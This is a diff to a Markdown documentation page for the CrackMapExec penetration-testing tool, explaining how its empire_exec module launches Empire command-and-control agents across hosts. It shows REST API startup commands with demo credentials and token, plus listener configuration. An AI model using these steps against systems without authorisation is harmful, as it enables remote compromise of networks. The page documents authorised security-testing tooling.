@@ -1,17 +1,23 @@
-# /!\ Currently not working, we need your help
----
-
-> https://github.com/byt3bl33d3r/CrackMapExec/issues/357
-
-
 # Getting Shells 101
 We all love shells and that's why CME makes it as easy as possible to get them! There really is something magical about shelling a /24
 
 
 # Empire Agent
+
+Empire Python3 : https://github.com/BC-SECURITY/Empire
+
 We can use the ```empire_exec``` module to execute an Empire Agent's initial stager. In the background, the module connects to Empire's RESTful API, generates a launcher for the specified listener and executes it.
 
-- First setup an Empire listener:
+- First setup the rest API:
+```
+#~ python powershell-empire --rest --user empireadmin --pass Password123!
+[*] Loading modules from: /home/byt3bl33d3r/Tools/Empire/lib/modules/
+ * Starting Empire RESTful API on port: 1337
+ * RESTful API token: l5l051eqiqe70c75dis68qjheg7b19di7n8auzml
+ * Running on https://0.0.0.0:1337/ (Press CTRL+C to quit)
+```
+
+- Second setup a listener:
 ```
 (Empire: listeners) > set Name test
 (Empire: listeners) > set Host 192.168.10.3
@@ -29,15 +35,6 @@ We can use the ```empire_exec``` module to execute an Empire Agent's initial sta
 (Empire: listeners) > 
 ```
 
-- Start up Empire's RESTful API server:
-```
-#~ python empire --rest --user empireadmin --pass Password123!
-
-[*] Loading modules from: /home/byt3bl33d3r/Tools/Empire/lib/modules/
- * Starting Empire RESTful API on port: 1337
- * RESTful API token: l5l051eqiqe70c75dis68qjheg7b19di7n8auzml
- * Running on https://0.0.0.0:1337/ (Press CTRL+C to quit)
-```
 The username and password that CME uses to authenticate to Empire's RESTful API are stored in the cme.conf file located at ~/.cme/cme.conf:
 
 ```
